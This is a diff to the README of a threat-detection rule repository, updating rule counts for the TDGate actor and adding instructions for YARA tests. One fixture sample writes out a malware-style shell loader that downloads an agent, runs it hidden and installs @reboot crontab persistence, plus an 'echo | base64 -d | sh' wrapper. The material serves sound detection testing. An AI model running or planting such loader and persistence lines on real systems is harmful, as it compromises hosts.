@@ -36,6 +36,7 @@ tests/
   benign-corpus/   Normal-traffic specs for false positive testing
   host/            Tests for the PowerShell host script (mocked cmdlets)
   sigma/           Sigma fixtures, benign events and the ECS field mapping
+  yara/            YARA fixtures for the TDGate loader rules and yara_validate.py, the runner that scans them
   validate.py      Test runner: builds pcaps, replays through Suricata, checks SIDs
   benign_check.py  FP checker: runs all rules against the benign corpus
   craft_pcap.py    Generates pcaps from YAML specs
@@ -81,16 +82,16 @@ Actor page: [actors/tdgates-operator-server-c2-rotations-and-shared-nemesiis-sou
 
 | File | Type | Rules |
 |------|------|-------|
-| `suricata/tdgates-operator-server-c2-rotations-and-shared-nemesiis-sources.rules` | Suricata | 14 (Cloudflare bootstrap, tunnel and bucket hostnames over TLS SNI, HTTP Host and DNS, `/httpsGate` and `/poolGate` requests, loader stage beacons, `/r/ok_` and `/hit` callbacks, `/dl/` and `/assets/` fetches, inbound delivery commands in the body, URI, headers and Cookie, operator-domain DNS lookups, operator-server downloads) |
-| `yara/tdgates-operator-server-c2-rotations-and-shared-nemesiis-sources.yar` | YARA | 7 (HTTPS gate fallback, pool and bootstrap slots, Windows PE, PHP edition stub and decoded form, Linux shell loaders, PowerShell loader) |
+| `suricata/tdgates-operator-server-c2-rotations-and-shared-nemesiis-sources.rules` | Suricata | 20 (Cloudflare bootstrap, tunnel and bucket hostnames over TLS SNI, HTTP Host and DNS, `/httpsGate` and `/poolGate` requests, loader stage beacons, `/r/ok_` and `/hit` callbacks, `/dl/` and `/assets/` fetches, inbound delivery commands in the body, URI, headers and Cookie, inbound `TD_PROJ=<label> sh` delivery commands in the same four places, operator-server loader URLs in a request body, the path token inside a Base64 blob next to `base64 -d`, operator-domain DNS lookups, operator-server downloads) |
+| `yara/tdgates-operator-server-c2-rotations-and-shared-nemesiis-sources.yar` | YARA | 7 (HTTPS gate fallback, pool and bootstrap slots, Windows PE, PHP edition stub and decoded form, Linux shell loaders including the October direct dropper and the Base64-wrapped December 11th loader, PowerShell loader in ASCII or UTF-16 text) |
 | `sigma/tdgates-operator-server-c2-rotations-and-shared-nemesiis-sources-linux-persistence.yml` | Sigma | 1 (cron watchdog, crontab installer, `.tdins.sh` and `.td-agent` commands) |
-| `sigma/tdgates-operator-server-c2-rotations-and-shared-nemesiis-sources-linux-files.yml` | Sigma | 1 (`.td-agent`, `.tdins.sh`, `.td.log`, lock and host-UUID files) |
+| `sigma/tdgates-operator-server-c2-rotations-and-shared-nemesiis-sources-linux-files.yml` | Sigma | 1 (`.td-agent`, `.tdins.sh`, `.td.log`, lock, host-UUID and `.dsync_rs` host-ID files, `/etc/cron.d/0hourly-sysstat`) |
 | `sigma/tdgates-operator-server-c2-rotations-and-shared-nemesiis-sources-windows-agent-launch.yml` | Sigma | 1 (temp-path agent launch with `--bypass` or `--nosb`, ProgramData miner helper) |
 | `sigma/tdgates-operator-server-c2-rotations-and-shared-nemesiis-sources-windows-iis-delivery.yml` | Sigma | 1 (`w3wp.exe` shells, `'-f[char]47` loader, `certutil` staging) |
-| `sigma/tdgates-operator-server-c2-rotations-and-shared-nemesiis-sources-windows-powershell.yml` | Sigma | 1 (PowerShell script blocks that fetch and start the Windows agent) |
+| `sigma/tdgates-operator-server-c2-rotations-and-shared-nemesiis-sources-windows-powershell.yml` | Sigma | 1 (PowerShell script blocks that fetch the agent from R2 or start `svchost.exe` or `tdx.exe` with `--bypass` or `--nosb`) |
 | `host/tdgates-operator-server-c2-rotations-and-shared-nemesiis-sources.ps1` | Host | 1 read-only Windows and IIS triage script (processes, temp, web-root and miner files, autostarts, indicator connections and DNS cache, optional event log search) |
 
-Part 2 also extends these Part 1 artifacts, which stay in the Part 1 files and are counted under Part 1: Suricata SIDs `1000876004` and `1000876005` (new domains), the three YARA rules (Windows PE builds), the Linux delivery Sigma rule (untagged `/dl/`, `/assets/`, operator addresses, `.td-agent`), and the Linux triage script (`.td-agent`, `.tdins.sh`, `--bypass` processes, cron entries, `/etc/hosts` pin).
+Part 2 also extends these Part 1 artifacts, which stay in the Part 1 files and are counted under Part 1: Suricata SIDs `1000876001` (`token` and `id` query parameters in any order), `1000876004` and `1000876005` (new domains), the three YARA rules (Windows PE builds), the Linux delivery Sigma rule (untagged `/dl/`, `/assets/`, operator addresses, the December 11th R2 bucket, pipes into `TD_PROJ=<label> sh`, `chmod` of `/tmp/.ia` or `.td-agent`, `.td-agent`), and the Linux triage script (`.td-agent`, `.tdins.sh`, `--bypass` processes, cron entries, `/etc/hosts` pin).
 
 ### VoidLink DDoS-for-hire botnet + Docker Engine API abuse
 
@@ -236,7 +237,7 @@ Rules for files that Cyfar WordPress honeypots caught but no report covers. Cont
 | `yara/misc/wordpress-php-backdoors.yar` | YARA | 6 (`wt_*` WordPress backdoor with its base64 dropper plugin and database dumper, fake Sucuri hidden-administrator plugin, Easypost SEO implant, User-Agent and cookie gated PHP backdoor, `pearcmd.php` `config-create` request body, CSS `@font-face` traversal that drops a PHP file) |
 | `semgrep/misc/wordpress-php.yml` | Semgrep | 8 (request input reaching code or command execution, backdated file times, decoded payload written into `mu-plugins` or a drop-in, hiding a fixed account from administrators, administrator created in code, off-screen SEO link block, function names split into string pieces, and `disable_functions` probing as context) |
 
-**Totals:** 63 Suricata rules, 41 YARA rules, 8 Semgrep rules, 13 Sigma rules, 22 host hunt commands. More rules land as new engagement reports publish.
+**Totals:** 69 Suricata rules, 41 YARA rules, 8 Semgrep rules, 13 Sigma rules, 22 host hunt commands. More rules land as new engagement reports publish.
 
 ## Rule naming
 
@@ -354,6 +355,41 @@ cases:
 ```
 
 `docker compose run --rm sigma-replay` runs every rule over your own JSON-lines events placed in `tests/sigma/replay/` (git-ignored) and reports hits per rule.
+
+## Running the YARA tests
+
+`tests/yara/yara_validate.py` compiles the TDGate rules in `yara/tdgate*.yar` and matches them against small byte strings that it builds in memory. Each case in `tests/yara/fixtures/*.yml` lists the rule names that must match; an empty list means no TDGate rule may match. The cases cover the shell and PowerShell loaders in their plain, Base64-wrapped, CRLF and UTF-16 forms, next to benign scripts that must stay quiet. Nothing is executed and no sample is needed.
+
+```bash
+pip install yara-python pyyaml
+python3 tests/yara/yara_validate.py    # from the repository root; exits 1 if any case fails
+```
+
+Set `RULES_ROOT` to point the runner at another checkout of the rules.
+
+### YARA fixture format
+
+```yaml
+cases:
+  - name: the same loader wrapped in echo of Base64 piped to base64 -d and sh
+    expect: [CYFAR_MALWARE_TDGate_Linux_Loader_Script]
+    base64_wrap: true
+    content: |
+      #!/bin/sh
+      D=/var/tmp
+      curl -fsL https://example.invalid/agent -o "$D/.td-agent" && chmod +x "$D/.td-agent"
+      nohup "$D/.td-agent" --bypass >/dev/null 2>&1 &
+      (crontab -l 2>/dev/null; echo "@reboot nohup '$D/.td-agent' --bypass >/dev/null 2>&1 &") | crontab -
+  - name: Base64 wrapper around an ordinary installer
+    expect: []
+    base64_wrap: true
+    content: |
+      #!/bin/sh
+      curl -fsSL https://example.invalid/install.sh -o /tmp/install.sh
+      sh /tmp/install.sh --prefix /opt/app
+```
+
+Optional case fields: `encoding: utf-16le` (saves the text as UTF-16LE with a byte order mark), `base64_wrap: true` (wraps the content as `echo '<base64>' | base64 -d | sh`) and `crlf: true` (converts every line ending to CRLF).
 
 ## Running the Windows host script tests
 
